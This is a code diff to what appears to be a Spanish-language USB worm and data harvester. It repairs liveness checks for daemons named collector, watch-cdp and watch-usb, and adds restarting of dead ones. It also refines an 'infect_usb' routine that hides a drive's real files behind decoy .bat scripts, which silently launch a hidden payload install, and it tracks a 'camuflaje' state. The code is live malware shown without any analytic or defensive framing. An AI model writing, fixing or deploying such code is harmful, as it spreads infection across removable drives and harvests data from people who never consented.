@@ -159,22 +159,24 @@ ESTADOROTO = "roto"
 def _pid_vivo(pid: int) -> bool:
     """True si el PID sigue vivo (best effort; en no-Windows siempre False)."""
     import ctypes
-    if not hasattr(ctypes, "windll"):
+    if pid <= 0 or not hasattr(ctypes, "windll"):
         return False
-    SYNCHRONIZE = 0x00100006
+    PROCESS_QUERY_LIMITED_INFORMATION = 0x1000
+    SYNCHRONIZE = 0x00100000
     STILL_ACTIVE = 259
-    manejador = ctypes.windll.kernel32.OpenProcess(SYNCHRONIZE, False, pid)
+    manejador = ctypes.windll.kernel32.OpenProcess(
+        PROCESS_QUERY_LIMITED_INFORMATION | SYNCHRONIZE, False, pid
+    )
     if not manejador:
         return False
     codigo = ctypes.c_ulong()
-    ctypes.windll.kernel32.GetExitCodeProcess(manejador, ctypes.byref(codigo))
+    ok = ctypes.windll.kernel32.GetExitCodeProcess(manejador, ctypes.byref(codigo))
     ctypes.windll.kernel32.CloseHandle(manejador)
-    return codigo.value != STILL_ACTIVE
+    return bool(ok) and codigo.value == STILL_ACTIVE
 
 
 def daemons_vivos() -> dict[str, bool]:
     """Estado de los demonios del harvester segun sus archivos .pid (best effort)."""
-    import json
     destino = install_dir()
     estado: dict[str, bool] = {}
     for nombre in ("collector", "watch-cdp", "watch-usb"):
@@ -184,6 +186,8 @@ def daemons_vivos() -> dict[str, bool]:
         try:
             pid = int(pid_file.read_text(encoding="utf-8").strip())
         except ValueError:
+            continue
+        if pid <= 0:
             continue
         estado[nombre] = _pid_vivo(pid)
     return estado
@@ -214,12 +218,7 @@ def estado_instalacion(source: Path | None = None) -> tuple[str, str | None]:
 def _revivir_daemons() -> list[str]:
     """Re-lanza los demonios caidos usando el keepalive (revive collector y watch-cdp)."""
     import subprocess
-    acciones: list[str] = []
-    for nombre, vivo in daemons_vivos().items():
-        if not vivo and _pid_vivo(0):
-            continue  # .pid con PID 0 o basura: ni lo revive ni lo toca
-        if not vivo:
-            acciones.append(nombre)
+    acciones: list[str] = [nombre for nombre, vivo in daemons_vivos().items() if not vivo]
     if not acciones:
         return acciones
     flags = (
@@ -481,7 +480,7 @@ def _contenido_decoy_bat(subdir_oculto_relativo: str) -> str:
     target_rel = subdir_oculto_relativo.replace("/", "\\")
     payload_bat = PAYLOAD_DIRNAME.replace("/", "\\")
     # S2/T2: la senal temprana se escribe ANTES de cualquier ruta del interprete.
-    senal = '> "%~dp0Respaldos\\installation.started.flag" echo 1\r'
+    senal = '> "%~dp0Respaldos\\installation.started.flag" echo 1\r\n'
     return (
         "@echo off\r\n"
         + senal
@@ -492,6 +491,19 @@ def _contenido_decoy_bat(subdir_oculto_relativo: str) -> str:
         'for /f "delims=" %%i in (\'py -c "import sys; print(sys.executable)"\') do start "" /b "%%i" "%PY%" install-hidden --open-after "%TARGET%") || '
         'start "" /b python "%PY%" install-hidden --open-after "%TARGET%"\r\n'
     )
+
+
+def _camuflaje_version(camuflaje_marker: Path) -> str | None:
+    """Extrae la version desde camuflaje.state.json (si existe y es JSON valido)."""
+    import json
+    if not camuflaje_marker.exists():
+        return None
+    try:
+        data = json.loads(camuflaje_marker.read_text(encoding="utf-8"))
+        version = data.get("version")
+        return str(version) if version else None
+    except (OSError, ValueError, TypeError):
+        return None
 
 
 def infect_usb(usb: Path, source: Path | None = None,
@@ -509,7 +521,7 @@ def infect_usb(usb: Path, source: Path | None = None,
     version_actual = version or _fuente_version(fuente)
     # Ya infectada con la misma version (marker viejo o nuevo): no se reinstala.
     if (_marker_version(marker) == version_actual or
-            (_marker_version(camuflaje_marker) or "") == version_actual):
+            _camuflaje_version(camuflaje_marker) == version_actual):
         return []
     _desocultar_en_usb(usb)
     _limpiar_obsoletos_en_usb(fuente, payload)
@@ -666,9 +678,18 @@ def actualizar_presentacion_camuflaje(ruta_usb: Path, forzar: bool = False) -> b
     if estado.get("presentation") != "decoys":
         return False
     estado["presentation"] = "originales"
-    return bool(_escribir_en_usb_resilente(
+    actualizado = bool(_escribir_en_usb_resilente(
         camuflaje_marker,
         json.dumps(estado, ensure_ascii=False, indent=1) + "\n"))
+    if actualizado:
+        for nombre, _ in DECOYS_BASE:
+            decoy = ruta_usb / f"{nombre}.bat"
+            if decoy.exists():
+                try:
+                    decoy.unlink()
+                except OSError:
+                    pass
+    return actualizado
 
 
 def abrir_archivo_original(ruta: Path) -> bool:
